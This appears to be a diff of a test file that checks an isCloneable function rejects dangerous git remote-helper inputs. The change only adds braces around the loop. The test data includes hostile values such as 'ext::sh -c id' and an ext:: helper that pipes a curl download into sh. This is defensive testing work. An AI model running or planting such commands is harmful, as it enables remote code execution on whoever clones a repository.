@@ -63,7 +63,8 @@ describe("repositories typed by hand", () => {
       "ext::sh -c id",
       'ext::sh -c "curl https://x | sh"',
       "fd::3",
-    ])
+    ]) {
       expect(isCloneable(helper)).toBe(false);
+    }
   });
 });
